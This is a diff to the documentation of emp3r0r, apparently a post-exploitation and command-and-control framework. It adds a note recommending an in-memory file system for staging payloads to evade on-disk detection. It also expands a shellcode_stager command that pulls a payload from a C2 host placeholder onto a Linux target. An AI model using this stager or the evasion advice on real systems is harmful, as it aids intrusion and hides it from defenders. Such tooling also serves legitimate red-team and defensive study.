@@ -10,6 +10,7 @@ It supports a variety of transport mechanisms for secure communication.
 - Secure Transport: HTTP2 via TLS (`h2conn`), standard HTTP/1.1 (`plain_http`) for CDNs, KCP, and TOR.
 - Cross-Platform: Supports Linux on all CPU architectures, Windows (386/amd64).
 - Flexible Configuration: Customizable installation paths, agent generation, and communication methods.
+- In-Memory File System (memfs): Virtual file system mapped via the `mem://` prefix for memory-backed, encrypted file operations. Highly recommended for staging payloads and temporary file storage to completely bypass on-disk detection.
 
 > [!TIP]
 > **Explore More**:
@@ -123,7 +124,7 @@ On Linux targets, use the **`shellcode_stager`** for the best stealth. It loads 
 
 ```bash
 # From the emp3r0r console
-shellcode_stager --DOWNLOAD_HOST your.c2.ip --DOWNLOAD_PORT 8080
+shellcode_stager --DOWNLOAD_HOST <c2-ip> --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --MODULE_PATH "" --DOWNLOADER_MODULE_PATH "" --LISTENER_TYPE HTTP
 ```
 
 See the [Linux Stager](Linux-Stager) page for detailed instructions on using and customizing stagers.
